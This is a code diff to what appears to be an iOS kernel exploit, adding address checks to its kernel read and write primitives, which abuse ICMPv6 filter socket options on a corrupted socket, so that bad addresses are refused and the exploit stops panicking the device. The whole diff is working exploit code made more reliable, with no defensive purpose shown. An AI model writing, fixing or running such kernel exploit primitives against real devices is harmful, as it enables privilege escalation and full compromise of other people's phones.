@@ -441,6 +441,15 @@ void physical_oob_write_mo(mach_port_t memoryObject, mach_vm_offset_t memoryObje
 
 void set_target_kaddr(uint64_t where)
 {
+	/* Last line of defence: copyio panics the whole phone when a copyout
+	 * source is not in the kernel range (copy_validate_kernel_addr @
+	 * copyio.c:217).  A wrong PCB pointer turns into exactly such an address,
+	 * so refuse anything that is not 0xffff....  Callers get EFAULT-free
+	 * garbage back instead of a panic. */
+	if ((where & 0xFFFF000000000000ULL) != 0xFFFF000000000000ULL) {
+		printf("[-] set_target_kaddr(%#llx) refused: not a kernel address\n", where);
+		return;
+	}
 	memset(controlData, 0, EARLY_KRW_LENGTH);
 	*(uint64_t *)controlData = where;
 	int res = setsockopt(controlSocket, IPPROTO_ICMPV6, ICMP6_FILTER, controlData, EARLY_KRW_LENGTH);
@@ -456,6 +465,11 @@ void early_kread(uint64_t where, void *read_buf, size_t size)
       printf("[!] error: (size > EARLY_KRW_LENGTH)\n");
       FAILURE(0);
     }
+    if ((where & 0xFFFF000000000000ULL) != 0xFFFF000000000000ULL) {
+		printf("[-] early_kread(%#llx,%zu) refused: not a kernel address\n", where, size);
+		memset(read_buf, 0, size);
+		return;
+	}
     set_target_kaddr(where);
     socklen_t read_data_length = size;
     int res = getsockopt(rwSocket, IPPROTO_ICMPV6, ICMP6_FILTER, read_buf, &read_data_length);
@@ -475,6 +489,10 @@ uint64_t early_kread64(uint64_t where)
 
 void early_kwrite32bytes(uint64_t where, uint8_t writeBuf[EARLY_KRW_LENGTH])
 {
+	if ((where & 0xFFFF000000000000ULL) != 0xFFFF000000000000ULL) {
+		printf("[-] early_kwrite(%#llx) refused: not a kernel address\n", where);
+		return;
+	}
 	set_target_kaddr(where);
 	int res = setsockopt(rwSocket, IPPROTO_ICMPV6, ICMP6_FILTER, writeBuf, EARLY_KRW_LENGTH);
 	if (res != 0) {
